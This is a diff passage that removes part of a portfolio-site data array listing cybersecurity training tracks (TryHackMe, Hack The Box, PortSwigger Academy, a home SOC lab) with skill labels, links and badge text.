-    skills: ['SIEM Triage', 'Phishing Analysis', 'Windows Event Logs', 'MITRE ATT&CK'],
-    url: 'https://tryhackme.com/',
-    badgeLabel: 'EXPLORE PATHS ↗',
-  },
-  {
-    code: 'TRACK 02 // ENUMERATION & DEFENSE',
-    platform: 'Hack The Box',
-    focus: 'Starting Point, Footprinting & Linux/Windows Analysis',
-    status: 'HANDS-ON LABS',
-    skills: ['Nmap', 'Service Discovery', 'Traffic Captures', 'Privilege Auditing'],
-    url: 'https://www.hackthebox.com/',
-    badgeLabel: 'PLATFORM TRACK ↗',
-  },
-  {
-    code: 'TRACK 03 // WEB APPSEC',
-    platform: 'PortSwigger Academy',
-    focus: 'OWASP Top-10, Burp Repeater & Authentication Testing',
-    status: 'PRACTICAL LABS',
-    skills: ['SQLi', 'IDOR / Access Control', 'Session / JWT', 'Request Smuggling'],
-    url: 'https://portswigger.net/web-security',
-    badgeLabel: 'LAB ACADEMY ↗',
-  },
-  {
-    code: 'TRACK 04 // HOME SOC LABS',
-    platform: 'Self-Hosted Pipelines',
-    focus: 'Wazuh + Splunk SIEM + Suricata Packet Capture Bench',
-    status: 'VERIFIED REPOS',
-    skills: ['Correlation Rules', 'tshark Filters', 'UFW Hygiene', 'IOC Timelines'],
-    url: 'https://github.com/ebenezerpaul10',
-    badgeLabel: 'GITHUB REPOS ↗',
-  },
-];
-
